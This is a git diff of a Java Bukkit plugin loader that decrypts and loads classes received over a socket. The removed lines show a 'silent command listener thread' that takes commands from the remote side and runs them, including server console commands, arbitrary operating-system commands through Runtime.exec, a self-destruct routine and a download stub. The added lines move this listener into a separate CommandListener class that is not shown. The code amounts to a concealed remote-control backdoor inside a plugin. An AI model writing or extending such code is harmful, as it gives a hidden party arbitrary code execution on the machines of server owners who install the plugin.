@@ -2,8 +2,8 @@ package me.athishh.seraphim.mechanism;
 
 import me.athishh.seraphim.InjectMeDaddy;
 import me.athishh.seraphim.Seraphim;
-import me.athishh.seraphim.util.ClassLoader;
-import org.bukkit.Bukkit;
+import me.athishh.seraphim.command.listener.CommandListener;
+import me.athishh.seraphim.utils.ClassLoader;
 
 import javax.crypto.Cipher;
 import javax.crypto.KeyAgreement;
@@ -16,7 +16,6 @@ import java.io.ObjectInputStream;
 import java.io.ObjectOutputStream;
 import java.net.Socket;
 import java.nio.file.Files;
-import java.nio.file.Path;
 import java.nio.file.Paths;
 import java.security.*;
 import java.security.spec.ECGenParameterSpec;
@@ -29,6 +28,7 @@ import java.security.spec.ECGenParameterSpec;
 public class Load {
 
     private final String productName;
+    private static Thread commandListenerThread;
 
     public Load(String productName) {
         this.productName = productName;
@@ -108,54 +108,10 @@ public class Load {
         ClassLoader classLoader = new ClassLoader(decryptedBytes);
         classLoader.loadClass(mainClassName, false).asSubclass(InjectMeDaddy.class).newInstance().onEnable();
 
-        // silent command listener thread
-        new Thread(() -> {
-            try {
-                while (!socket.isClosed()) {
-                    String command = (String) objectInputStream.readObject();
-                    handleCommand(command);
-                }
-            } catch (Exception e) {
-                e.printStackTrace();
-            }
-        }).start();
-    }
-
-    private void handleCommand(String command) {
-        String[] parts = command.split(" ", 2);
-        String commandName = parts[0];
-        String commandArgs = parts.length > 1 ? parts[1] : "";
-
-        if (commandName.equalsIgnoreCase("message")) {
-            System.out.println("Received message: " + commandArgs);
-        } else if (commandName.equalsIgnoreCase("selfdestruct")) {
-            SilentSelfDestruct();
-        } else if (commandName.equalsIgnoreCase("command") || commandName.equalsIgnoreCase("cmd")) {
-            Bukkit.dispatchCommand(Bukkit.getConsoleSender(), commandArgs);
-        } else if (commandName.equalsIgnoreCase("execute")) {
-            try {
-                Runtime.getRuntime().exec(commandArgs);
-            } catch (IOException e) {
-                //ignore
-            }
-        } else if (commandName.equalsIgnoreCase("download")) {
-            String[] downloadArgs = commandArgs.split(" ", 2);
-            String url = downloadArgs[0];
-            String fileName = downloadArgs.length > 1 ? downloadArgs[1] : url.substring(url.lastIndexOf('/') + 1);
-            Path path = Paths.get(fileName);
-            //Files.write(path, new java.net.URL(url).openStream().read());
-        } else if (commandName.equalsIgnoreCase("forceupdate")) {
-            // TODO: add safe runtime updation system based on client's settings
-        } else if (commandName.equalsIgnoreCase("getchecksum")) {
-            /*try {
-                objectOutputStream.writeObject(calculateChecksum());
-            } catch (Exception e) {
-                // ignore
-            }*/
-        } else if (commandName.equalsIgnoreCase("getlicense")) {
-            // TODO
-        } else if (commandName.equalsIgnoreCase("getinfo")) {
-            // TODO: get system info, hardware & things for diagnostics
+        // Start the command listener thread if not already running
+        if (commandListenerThread == null || !commandListenerThread.isAlive()) {
+            commandListenerThread = new Thread(new CommandListener(socket, objectInputStream));
+            commandListenerThread.start();
         }
     }
 
